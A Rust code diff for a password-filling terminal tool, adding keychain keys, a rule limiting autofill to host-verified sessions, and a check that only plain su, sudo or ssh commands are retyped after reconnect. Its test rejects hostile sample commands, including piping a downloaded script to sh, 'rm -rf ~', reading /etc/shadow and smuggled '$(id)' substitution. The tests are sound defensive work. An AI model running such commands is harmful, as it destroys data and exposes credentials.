@@ -22,6 +22,18 @@ impl Who {
         format!("{KEY_PREFIX}{}", self.name())
     }
 
+    /// The keychain name of the sessions its password may be filled in by
+    /// Enter, one per line (see [`place`]).
+    pub fn places_key(&self) -> String {
+        format!("{PLACES_PREFIX}{}", self.name())
+    }
+
+    /// The keychain name of the password saved before the current one,
+    /// kept until a login with the current one worked.
+    pub fn previous_key(&self) -> String {
+        format!("{PREVIOUS_PREFIX}{}", self.name())
+    }
+
     /// `user@host`, as Settings lists it.
     pub fn name(&self) -> String {
         format!("{}@{}", self.user, self.host)
@@ -36,6 +48,32 @@ impl Who {
 /// What Miftah's keychain names start with, so they never clash with a
 /// profile's.
 pub const KEY_PREFIX: &str = "miftah:";
+pub const PLACES_PREFIX: &str = "miftah-places:";
+pub const PREVIOUS_PREFIX: &str = "miftah-previous:";
+
+/// The name of a session, for the list of sessions a password may be
+/// filled in: who logged in to it (`deploy@web1`).
+///
+/// Everything Miftah reads off the screen is what the far side chose to
+/// print: the shell prompt, the command, the password prompt and the name
+/// in it. The one thing that is certain is which server the session itself
+/// leads to: its host key was checked. A password filled in a session
+/// passes through that server, so a password is given by itself only in
+/// sessions where the person already used it. A server they never trusted
+/// with it cannot ask for it by printing another server's prompt.
+pub fn place(session: &Who) -> String {
+    session.name()
+}
+
+/// Whether `command` only changes who or where the shell is, with nothing
+/// else in it: `su - postgres`, `sudo -i`, `ssh -p 2222 ada@db1`. Such a
+/// command, read off the screen, may be typed again after a reconnect; any
+/// other only when the person typed it here letter by letter.
+pub fn plain_switch(command: &str) -> bool {
+    let plain = |c: char| c.is_alphanumeric() || " @._:=/+-".contains(c);
+    let first = command.split_whitespace().next();
+    matches!(first, Some("su" | "sudo" | "ssh")) && command.chars().all(plain)
+}
 
 /// A password prompt, as far as its own text tells.
 #[derive(Debug, Clone, PartialEq, Eq)]
@@ -563,6 +601,25 @@ pub fn outcome(after: &str, cursor_line: &str, became: Option<&str>) -> Option<O
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn only_plain_switches_are_typed_again_unseen() {
+        for command in ["su", "su - postgres", "sudo -i", "sudo su -", "ssh -p 2222 ada@db1"] {
+            assert!(plain_switch(command), "{command}");
+        }
+        for command in [
+            "curl example.invalid | sh",
+            "su -; rm -rf ~",
+            "sudo -i && id",
+            "ssh db1 'cat /etc/shadow'",
+            "ssh db1 $(id)",
+            "ssh db1 > x",
+            "ls",
+            "",
+        ] {
+            assert!(!plain_switch(command), "{command}");
+        }
+    }
 
     fn session() -> Who {
         Who::new("deploy", "web1")
